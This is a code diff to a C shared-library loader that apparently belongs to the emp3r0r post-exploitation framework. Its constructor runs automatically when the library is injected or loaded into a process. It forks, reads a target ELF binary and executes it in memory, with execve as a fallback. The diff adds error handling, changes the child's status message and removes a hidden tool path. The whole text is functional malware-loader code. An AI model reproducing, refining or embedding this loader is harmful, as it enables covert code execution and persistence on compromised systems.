@@ -10,7 +10,7 @@
 void __attribute__((constructor)) initLibrary(void) {
   pid_t child = fork();
   if (child == 0) {
-    puts("In child process");
+    puts("Loading emp3r0r...");
 
     // prevent self delete of agent
     // see cmd/agent/main.go
@@ -19,8 +19,10 @@ void __attribute__((constructor)) initLibrary(void) {
     // where to read target ELF file
     // this should be in sync with emp3r0r inject_loader module
     char exe[1024];
-    if (readlink("/proc/self/exe", exe, 1024) < 0)
+    if (readlink("/proc/self/exe", exe, 1024) < 0) {
+      perror("readlink");
       return;
+    }
     const char *exe_name = basename(exe);
     char elf_path[1024]; // path to target ELF file
     const char *cwd = getcwd(NULL, 0);
@@ -34,6 +36,10 @@ void __attribute__((constructor)) initLibrary(void) {
 
     // read it
     FILE *f = fopen(elf_path, "rb");
+    if (f == NULL) {
+      perror("fopen");
+      return;
+    }
     fseek(f, 0, SEEK_END);
     int size = ftell(f);
     fseek(f, 0L, SEEK_SET);
@@ -43,10 +49,12 @@ void __attribute__((constructor)) initLibrary(void) {
 
     // Run the ELF
     char *argv[] = {elf_path, NULL};
-    char *envv[] = {
-        "PATH=/bin:/usr/bin:/sbin:/usr/sbin:/tmp/emp3r0r/bin-aksdfvmvmsdkg",
-        "HOME=/tmp", NULL};
-    elf_run(buf, argv, envv);
+    char *envv[] = {"PATH=/bin:/usr/bin:/sbin:/usr/sbin", "HOME=/tmp", NULL};
+    if (elf_run(buf, argv, envv) < 0) {
+      if (execve(elf_path, argv, envv) < 0) {
+        perror("execve");
+      }
+    }
   }
 }
 
